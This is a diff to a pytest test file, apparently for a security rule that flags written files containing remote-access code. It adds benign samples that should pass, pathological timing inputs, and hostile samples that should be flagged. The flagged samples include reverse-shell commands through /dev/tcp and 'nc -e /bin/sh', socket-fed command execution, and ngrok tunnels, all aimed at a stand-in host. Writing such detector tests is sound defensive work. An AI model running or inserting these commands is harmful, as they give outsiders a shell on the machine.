@@ -353,11 +353,12 @@ def test_qa2_shell():
 
 
 @pytest.mark.parametrize("text", ["import subprocess;nc=" + "'\\" * 90_000, "import subprocess;nc=" + '"\\' * 90_000,
-                                  "import socket;exec(" + "`" * 45_000, "import socket;" + "exec((" * 12_000,
+                                  "import socket;exec(" + "`" * 45_000, "system(x);nc;" + "<<A\n" * 40_000,
+                                  "import socket;" + "exec((" * 12_000,
                                   "import socket;" + "for a in s.recv" * 9000,
                                   "system(x);nc;" + "\n" * 180_000, "system(x);nc;" + " \n" * 90_000,
                                   "import socket;os.system(x);" + "`" * 100_000,
-                                  "import socket;os.system(x);d=s.recv(1)\n" + "x=`${\n" * 15_000], ids=range(9))
+                                  "import socket;os.system(x);d=s.recv(1)\n" + "x=`${\n" * 15_000], ids=range(10))
 def test_qa2_no_blowup(text):
     t = time.perf_counter()
     _rule(_ev("Write", file_path="/r/app/x.py", content=text))
@@ -378,6 +379,20 @@ def test_qa2_no_blowup(text):
     ('pl', "=head1 X\n\n`ngrok http 80`\n\n=cut\nsystem('ls');\n"),
     ('pl', 'die "Run `ngrok http 80` first\\n";\n'),
     ('pl', 'use IO::Socket;while(<$fh>){ chomp; system($_); }\n'),
+    ('py', "import subprocess\nsubprocess.run(['sudo','systemctl','status','ssh'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['sudo','apt','install','-y','tmate'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['env','A=b','make'])\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n    s = socket.create_connection(('localhost', port))\n    data = s.recv(64)\n    return data == b'+PONG'\n\ndef pack(data):\n    subprocess.run(['gzip', data], check=True)\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n    s = socket.create_connection(('localhost', port))\n    line = s.recv(64)\n    return line == b'+PONG'\n\ndef k():\n    for line in open('pids'):\n        subprocess.run(['kill', line.strip()])\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n    s = socket.create_connection(('localhost', port))\n    out = s.recv(64)\n    return out == b'+PONG'\n\ndef logs():\n    out = subprocess.check_output(['docker','ps','-q']).decode()\n    subprocess.run(['docker','logs', out.strip()])\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n    s = socket.create_connection(('localhost', port))\n    resp = s.recv(64)\n    return resp == b'+PONG'\n\nclass A:\n    def f(self, resp):\n        subprocess.run(['x', resp])\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n\ts = socket.create_connection(('localhost', port))\n\tdata = s.recv(64)\n\treturn data == b'+PONG'\n\ndef pack(data):\n\tsubprocess.run(['gzip', data], check=True)\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n\ts = socket.create_connection(('localhost', port))\n\tline = s.recv(64)\n\treturn line == b'+PONG'\n\ndef k():\n\tfor line in open('pids'):\n\t\tsubprocess.run(['kill', line.strip()])\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n\ts = socket.create_connection(('localhost', port))\n\tout = s.recv(64)\n\treturn out == b'+PONG'\n\ndef logs():\n\tout = subprocess.check_output(['docker','ps','-q']).decode()\n\tsubprocess.run(['docker','logs', out.strip()])\n"),
+    ('py', "import socket, subprocess\ndef ping(port):\n\ts = socket.create_connection(('localhost', port))\n\tresp = s.recv(64)\n\treturn resp == b'+PONG'\n\nclass A:\n\tdef f(self, resp):\n\t\tsubprocess.run(['x', resp])\n"),
+    ('py', "import socket\nfrom subprocess import Popen, PIPE\ns=socket.socket()\nd=s.recv(9)\np=Popen(['jq','.'], stdin=PIPE)\np.communicate(d)\n"),
+    ('rb', "puts <<~EOS\n  Start:\n  `ngrok http 80`\nEOS\nsystem('ls')\n"),
+    ('pl', "system('ls');\n__END__\n`ngrok http 80`\n"),
 ])
 def test_qa3_prose_backticks_pass(ext, text):
     assert _rule(_ev("Write", file_path="/r/app/f." + ext, content=text)) is None
@@ -400,6 +415,18 @@ def test_qa3_prose_backticks_pass(ext, text):
     ('py', 'import socket\nfrom subprocess import *\ns=socket.socket()\nc=s.recv(1024).decode()\nrun(c,shell=True)\n'),
     ('js', "const s=require('net').connect(1,'h');const {spawn}=require('child_process');s.on('data',d=>{const [cmd,...args]=d.toString().trim().split(' ');const p=spawn(cmd,args);p.stdout.pipe(s);})"),
     ('py', "import socket, subprocess\ns=socket.socket()\np=subprocess.Popen(['bash'], stdin=subprocess.PIPE)\ndata=s.recv(9)\np.communicate(data)\n"),
+    ('py', "import subprocess\nsubprocess.run(['sudo','bash','-c','bash -i >& /dev/tcp/h/1 0>&1'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['sudo','nc','-e','/bin/sh','h','1'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['nohup','ngrok','http','80'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['sudo','systemctl','start','ssh'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['timeout','9','nc','-e','/bin/sh','h','1'])\n"),
+    ('py', "import subprocess\nsubprocess.run(['env','A=b','ngrok','http','80'])\n"),
+    ('py', "import subprocess\nsubprocess.run(shlex.split('ngrok http 80'))\n"),
+    ('js', "const {spawn}=require('child_process');spawn('nohup',['ngrok','http','80'],{detached:true})"),
+    ('rb', "Dir['lib/*.rb'].each { |f| require f }\n`ngrok http 80`\n"),
+    ('rb', "Process.spawn('ngrok http 80')\n"),
+    ('rb', '%x[nc -e /bin/sh h 1]\n'),
+    ('rb', "puts 'a' if `ngrok http 80`\n"),
 ])
 def test_qa3_backtick_commands_ask(ext, text):
     assert _rule(_ev("Write", file_path="/r/app/f." + ext, content=text)) is not None
